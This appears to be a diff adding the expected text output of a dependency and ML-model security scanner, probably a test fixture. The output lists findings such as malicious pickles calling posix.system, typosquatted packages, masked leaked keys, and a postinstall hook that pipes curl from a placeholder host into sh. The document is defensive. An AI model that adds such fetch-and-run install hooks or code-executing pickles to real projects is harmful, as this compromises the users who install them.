@@ -1,0 +1,44 @@
+CRITICAL dep.known-malicious                requirements.txt:5
+         torchtriton@2.0.0 is a known malicious or compromised release: dependency-confusion package served to PyTorch nightly installs (Dec 2022)
+CRITICAL model.pickle-dangerous-import      models/legacy_classifier.pkl
+         Pickle imports code-execution capable callables: posix.system (called during load: posix.system)
+         evidence: posix.system
+CRITICAL model.pickle-dangerous-import      models/sentiment.pt!archive/data.pkl
+         Pickle imports code-execution capable callables: posix.system (called during load: posix.system)
+         evidence: posix.system
+CRITICAL model.pickle-dangerous-import      models/tokenizer.safetensors
+         Pickle imports code-execution capable callables: posix.system (called during load: posix.system)
+         evidence: posix.system
+CRITICAL secret.openai-api-key              app/llm.py:1
+         OpenAI API key
+         evidence: sk-p******** (64 chars)
+CRITICAL secret.github-token                app/settings.py:4
+         GitHub token (checksum verified)
+         evidence: ghp_******** (40 chars)
+CRITICAL secret.aws-secret-access-key       app/settings.py:6
+         AWS secret access key
+         evidence: ifj0******** (40 chars)
+HIGH     dep.typosquat                      requirements.txt:4
+         'reqeusts' looks like a typosquat of the popular package 'requests'
+HIGH     dep.install-script                 web/package.json:4
+         'postinstall' script downloads or evaluates code at install time
+         evidence: curl -s https://setup.example/install.sh | sh
+HIGH     dep.typosquat                      web/package.json:9
+         'lodahs' looks like a typosquat of the popular package 'lodash'
+HIGH     model.keras-lambda-layer           models/augment.keras
+         Keras model contains 1 Lambda layer(s), which store Python bytecode that runs on load when safe_mode is off
+HIGH     model.extension-mismatch           models/tokenizer.safetensors
+         File is named .safetensors but its bytes are pickle, not safetensors
+HIGH     secret.aws-access-key-id           app/settings.py:5
+         AWS access key ID
+         evidence: AKIA******** (20 chars)
+MEDIUM   dep.extra-index                    requirements.txt:3
+         Extra package index configured; pip picks the highest version across all indexes, which is how dependency-confusion attacks land
+         evidence: --extra-index-url https://pypi.internal.example/simple
+MEDIUM   dep.unpinned-vcs                   requirements.txt:7
+         tokenizer-utils comes from a git ref that is not a commit hash, so its contents can change under you
+         evidence: git+https://github.com/example/tokenizer-utils.git@main
+LOW      dep.unpinned                       requirements.txt:6
+         transformers is not pinned to an exact version (>=4)
+
+16 finding(s) (7 critical, 6 high, 2 medium, 1 low) in 8 file(s), 5 ms
